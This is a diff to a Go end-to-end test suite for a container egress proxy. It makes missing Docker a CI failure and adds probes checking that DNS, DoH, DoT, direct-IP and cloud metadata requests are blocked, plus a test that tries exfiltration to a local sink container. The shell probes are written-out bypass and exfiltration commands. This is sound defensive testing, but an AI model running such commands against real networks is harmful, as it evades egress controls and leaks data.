@@ -34,19 +34,47 @@ const (
 	e2eProxyImage  = "artex-egress-proxy:e2e-g"
 )
 
+// e2eRequired: ARTEX_E2E_REAL_REQUIRED=1 turns every "runtime absent" skip
+// into a hard failure, so CI can never go green on a silently skipped real
+// proof. The dedicated CI step (see the workflow patch prepared with this
+// change) sets it; local runs without Docker still skip honestly.
+func e2eRequired() bool { return os.Getenv("ARTEX_E2E_REAL_REQUIRED") == "1" }
+
+func e2eSkipOrFail(t *testing.T, format string, args ...any) {
+	t.Helper()
+	if e2eRequired() {
+		t.Fatalf("ARTEX_E2E_REAL_REQUIRED=1 but real E2E cannot run: "+format, args...)
+	}
+	t.Skipf(format, args...)
+}
+
+// e2eEvidence records a PASS marker where CI can see it: stdout (captured
+// by go test unless -v), the test log, and — when ARTEX_E2E_EVIDENCE_DIR is
+// set — a marker file the workflow step greps after the run.
+func e2eEvidence(t *testing.T, marker string) {
+	t.Helper()
+	fmt.Println(marker)
+	t.Log(marker)
+	if dir := os.Getenv("ARTEX_E2E_EVIDENCE_DIR"); dir != "" {
+		if err := os.MkdirAll(dir, 0o755); err == nil {
+			_ = os.WriteFile(filepath.Join(dir, marker+".txt"), []byte(marker+"\n"), 0o644)
+		}
+	}
+}
+
 func dockerCLI(t *testing.T) string {
 	t.Helper()
 	if os.Getenv("ARTEX_E2E_REAL") == "0" {
-		t.Skip("ARTEX_E2E_REAL=0: real Docker E2E opted out")
+		e2eSkipOrFail(t, "ARTEX_E2E_REAL=0: real Docker E2E opted out")
 	}
 	cli, err := exec.LookPath("docker")
 	if err != nil {
-		t.Skip("no docker CLI: real Docker E2E cannot run here")
+		e2eSkipOrFail(t, "no docker CLI: real Docker E2E cannot run here")
 	}
 	ctx, cancel := context.WithTimeout(context.Background(), 15*time.Second)
 	defer cancel()
 	if out, err := exec.CommandContext(ctx, cli, "info", "--format", "{{.ServerVersion}}").CombinedOutput(); err != nil {
-		t.Skipf("docker daemon unreachable (%v): %s", err, strings.TrimSpace(string(out)))
+		e2eSkipOrFail(t, "docker daemon unreachable (%v): %s", err, strings.TrimSpace(string(out)))
 	}
 	return cli
 }
@@ -134,7 +162,7 @@ CMD ["sleep", "infinity"]
 	})
 	ctx := context.Background()
 	if err := backend.Ping(ctx); err != nil {
-		t.Skipf("docker backend ping failed, treating as no usable daemon: %v", err)
+		e2eSkipOrFail(t, "docker backend ping failed, treating as no usable daemon: %v", err)
 	}
 	taskID := fmt.Sprintf("g%d", time.Now().Unix()%100000)
 	t.Cleanup(func() {
@@ -165,10 +193,17 @@ probe_dns EMBEDDED_AAAA @127.0.0.11 example.com AAAA
 probe_dns ALT_UDP       @8.8.8.8 example.com A
 probe_dns ALT_TCP       +tcp @8.8.8.8 example.com A
 probe_dns ALT2_UDP      @1.1.1.1 example.com A
+probe_dns EMBEDDED_TCP  +tcp @127.0.0.11 example.com A
+probe_dns EMBEDDED_TCP6 +tcp @127.0.0.11 example.com AAAA
+probe_dns ALT_V6_UDP    @2606:4700:4700::1111 example.com A
+probe_dns ALT_V6_TCP    +tcp @2001:4860:4860::8888 example.com AAAA
 if getent hosts example.com >/dev/null 2>&1; then echo "GETENT=LEAK"; else echo "GETENT=BLOCKED"; fi
 if python3 -c 'import socket; socket.getaddrinfo("example.com", 80)' >/dev/null 2>&1; then echo "PYDNS=LEAK"; else echo "PYDNS=BLOCKED"; fi
 if curl --noproxy '*' -sS -m 3 -o /dev/null 'https://1.1.1.1/dns-query?name=example.com&type=A' -H 'accept: application/dns-json' 2>/dev/null; then echo "DOH_DIRECT=LEAK"; else echo "DOH_DIRECT=BLOCKED"; fi
 if nc -z -w 3 8.8.8.8 853 2>/dev/null; then echo "DOT_DIRECT=LEAK"; else echo "DOT_DIRECT=BLOCKED"; fi
+if curl --noproxy '*' -sS -m 3 -o /dev/null 'https://8.8.8.8/resolve?name=example.com&type=A' 2>/dev/null; then echo "DOH_HTTPS_IP=LEAK"; else echo "DOH_HTTPS_IP=BLOCKED"; fi
+if curl --noproxy '*' -sS -m 3 -o /dev/null 'https://cloudflare-dns.com/dns-query?name=example.com&type=A' -H 'accept: application/dns-json' 2>/dev/null; then echo "DOH_HOST=LEAK"; else echo "DOH_HOST=BLOCKED"; fi
+if python3 -c 'import socket,ssl; c=ssl.create_default_context(); s=c.wrap_socket(socket.create_connection(("1.1.1.1",853),3),server_hostname="one.one.one.one")' >/dev/null 2>&1; then echo "DOT_TLS=LEAK"; else echo "DOT_TLS=BLOCKED"; fi
 if curl --noproxy '*' -sS -m 3 -o /dev/null http://1.1.1.1/ 2>/dev/null; then echo "DIRECT_IP=LEAK"; else echo "DIRECT_IP=BLOCKED"; fi
 echo "META=$(curl -sS -m 5 -o /dev/null -w '%{http_code}' http://169.254.169.254/latest/meta-data/ 2>/dev/null || echo ERR)"
 echo "OUTSCOPE=$(curl -sS -m 5 -o /dev/null -w '%{http_code}' http://example.org/ 2>/dev/null || echo ERR)"
@@ -193,9 +228,12 @@ echo "INSCOPE=$(curl -sS -m 10 -o /dev/null -w '%{http_code}' http://example.com
 	t.Logf("real docker probe:\n%s\nstderr:\n%s", res.Stdout, res.Stderr)
 	for _, want := range []string{
 		"EMBEDDED_A=BLOCKED", "EMBEDDED_AAAA=BLOCKED",
+		"EMBEDDED_TCP=BLOCKED", "EMBEDDED_TCP6=BLOCKED",
 		"ALT_UDP=BLOCKED", "ALT_TCP=BLOCKED", "ALT2_UDP=BLOCKED",
+		"ALT_V6_UDP=BLOCKED", "ALT_V6_TCP=BLOCKED",
 		"GETENT=BLOCKED", "PYDNS=BLOCKED",
-		"DOH_DIRECT=BLOCKED", "DOT_DIRECT=BLOCKED", "DIRECT_IP=BLOCKED",
+		"DOH_DIRECT=BLOCKED", "DOH_HTTPS_IP=BLOCKED", "DOH_HOST=BLOCKED",
+		"DOT_DIRECT=BLOCKED", "DOT_TLS=BLOCKED", "DIRECT_IP=BLOCKED",
 		"META=403", "OUTSCOPE=403", "LOOPBACK=403",
 		"INSCOPE=200",
 	} {
@@ -230,9 +268,111 @@ echo "INSCOPE=$(curl -sS -m 10 -o /dev/null -w '%{http_code}' http://example.com
 	if !loopbackDenied {
 		t.Errorf("audit log lacks denied loopback (127.0.0.1) decision:\n%s", audit)
 	}
+	// IP pinning effectively used: the allowed example.com connection was
+	// dialled to the proxy-resolved, pinned address recorded in the audit
+	// (resolved_ip), while every direct-IP/DNS path above was blocked —
+	// the pinned proxy path is the only one that reached the target.
+	pinned := false
+	for _, line := range strings.Split(string(audit), "\n") {
+		if strings.Contains(line, "example.com") && strings.Contains(line, `"decision":"allow"`) &&
+			strings.Contains(line, `"resolved_ip":"`) && !strings.Contains(line, `"resolved_ip":""`) {
+			pinned = true
+		}
+	}
+	if !pinned {
+		t.Errorf("audit log lacks pinned resolved_ip on allowed example.com:\n%s", audit)
+	}
+	e2eDockerSinkExfil(t, cli, backend, taskID)
 	if !t.Failed() {
-		// Explicit marker: CI runs without -v, so a passing real proof
-		// would otherwise be indistinguishable from a skip in the log.
-		fmt.Println("ARTEX_E2E_REAL_DOCKER=PASS")
+		e2eEvidence(t, "ARTEX_E2E_REAL_DOCKER=PASS")
+	}
+}
+
+// e2eDockerSinkExfil proves DNS exfiltration never reaches a controlled
+// authoritative sink: a sink container on the egress network records every
+// DNS query (UDP+TCP) and HTTP hit it receives; the worker then tries to
+// exfiltrate a unique label straight to the sink (dig @sinkIP, TCP dig,
+// direct HTTP). The sink log must contain zero occurrences of the label.
+// If worker egress isolation ever regresses to direct routing, the label
+// lands in the sink log and this fails with the evidence attached.
+func e2eDockerSinkExfil(t *testing.T, cli string, backend *DockerBackend, taskID string) {
+	t.Helper()
+	sinkDir := t.TempDir()
+	_ = os.Chmod(sinkDir, 0o777)
+	sinkPy := `
+import socket, threading, http.server
+def log(kind, data):
+    with open("/sink/hits.log", "a") as f:
+        f.write(kind + " " + repr(data) + "\n")
+def udp():
+    s = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+    s.bind(("0.0.0.0", 53))
+    while True:
+        data, _ = s.recvfrom(4096)
+        log("dns-udp", data)
+def tcp():
+    s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+    s.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
+    s.bind(("0.0.0.0", 53)); s.listen(5)
+    while True:
+        c, _ = s.accept()
+        log("dns-tcp", c.recv(4096)); c.close()
+class H(http.server.BaseHTTPRequestHandler):
+    def do_GET(self):
+        log("http", self.path)
+        self.send_response(200); self.end_headers(); self.wfile.write(b"SINK")
+    def log_message(self, *a): pass
+threading.Thread(target=udp, daemon=True).start()
+threading.Thread(target=tcp, daemon=True).start()
+http.server.HTTPServer(("0.0.0.0", 80), H).serve_forever()
+`
+	if err := os.WriteFile(filepath.Join(sinkDir, "sink.py"), []byte(sinkPy), 0o644); err != nil {
+		t.Fatal(err)
+	}
+	name := "artex-g-sink-" + taskID
+	_ = exec.Command(cli, "rm", "-f", name).Run()
+	out, err := exec.Command(cli, "run", "-d", "--name", name,
+		"--network", "artex-g-egress-net",
+		"-v", sinkDir+":/sink:rw",
+		"--user", "0:0", "--entrypoint", "python3",
+		e2eWorkerImage, "/sink/sink.py").CombinedOutput()
+	if err != nil {
+		t.Fatalf("start sink container: %v\n%s", err, out)
+	}
+	t.Cleanup(func() { _ = exec.Command(cli, "rm", "-f", name).Run() })
+	ipOut, err := exec.Command(cli, "inspect", "-f",
+		`{{range .NetworkSettings.Networks}}{{.IPAddress}}{{end}}`, name).Output()
+	if err != nil {
+		t.Fatalf("inspect sink: %v", err)
+	}
+	sinkIP := strings.TrimSpace(string(ipOut))
+	if sinkIP == "" {
+		t.Fatal("sink container has no egress-network IP")
+	}
+	time.Sleep(500 * time.Millisecond)
+	label := fmt.Sprintf("exfil%d", time.Now().UnixNano()%100000000)
+	script := fmt.Sprintf(`
+dig +time=2 +tries=1 @%[1]s %[2]s.exfil.test A >/dev/null 2>&1; echo "SINK_UDP=done"
+dig +tcp +time=2 +tries=1 @%[1]s %[2]s.exfil.test A >/dev/null 2>&1; echo "SINK_TCP=done"
+curl --noproxy '*' -sS -m 3 -o /dev/null http://%[1]s/%[2]s 2>/dev/null; echo "SINK_HTTP=done"
+curl -sS -m 5 -o /dev/null -w 'SINK_PROXY=%%{http_code}\n' http://%[1]s/%[2]s 2>/dev/null || echo "SINK_PROXY=ERR"
+`, sinkIP, label)
+	res, err := backend.Exec(context.Background(), taskID, ExecRequest{
+		Argv:         []string{"bash", "-c", script},
+		Workdir:      "/workspace",
+		TimeoutMS:    60000,
+		ScopeDomains: []string{"example.com"},
+	})
+	if err != nil {
+		t.Fatalf("sink exfil probe exec: %v", err)
+	}
+	t.Logf("sink probe (sink=%s label=%s):\n%s", sinkIP, label, res.Stdout)
+	if !strings.Contains(res.Stdout, "SINK_PROXY=403") {
+		t.Errorf("proxy did not refuse sink IP with 403:\n%s", res.Stdout)
+	}
+	time.Sleep(500 * time.Millisecond)
+	hits, _ := os.ReadFile(filepath.Join(sinkDir, "hits.log"))
+	if strings.Contains(string(hits), label) {
+		t.Errorf("DNS/HTTP exfiltration REACHED the sink (label %s):\n%s", label, hits)
 	}
 }
